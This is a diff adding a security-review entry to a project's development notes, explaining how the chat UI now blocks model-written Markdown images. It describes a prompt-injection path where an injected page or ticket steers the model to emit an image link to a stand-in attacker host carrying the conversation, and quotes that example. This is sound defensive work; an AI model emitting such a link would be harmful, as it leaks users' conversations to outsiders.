@@ -1595,3 +1595,21 @@ URL scheme, the renderer, both scripts, `toolImage` selection, `ToolImage`,
 the lazy chat panel and table, the sweep deleting thumbnails, `data:push`
 nulling them and the maintenance tag; the intake E2E now sees the approved
 image's thumbnails written after approval.
+
+### 2026-10-05 — security review: the chat draws no image the model wrote
+
+The chat's Markdown (`MessageResponse`) kept streamdown's default `harden`, which allows an image
+from any origin and `data:` images. A model steered by an injected web page, manual passage or
+ticket could write `![x](https://attacker/?d=…)` with the conversation in the query string, and the
+browser would fetch it the moment the answer streamed in — no click, and no Content-Security-Policy
+to stop it. Now, two layers, either enough alone:
+
+- `harden` runs with no allowed image prefixes, `allowDataImages: false` and the `text-only` block
+  policy, so an image becomes its alt text (or nothing);
+- `MESSAGE_MARKDOWN` maps `img` to a `<span>` of its alt text.
+
+The chat's own images (the QR card, photos, product images) come from data parts, never from the
+model's Markdown, so nothing it draws today changes. Links are unchanged: they need a click.
+
+Test: `components/chat/ChatMarkdownImages.test.tsx` (an `https:` and a `data:` image in an answer
+render no `<img>`; the alt text stays).
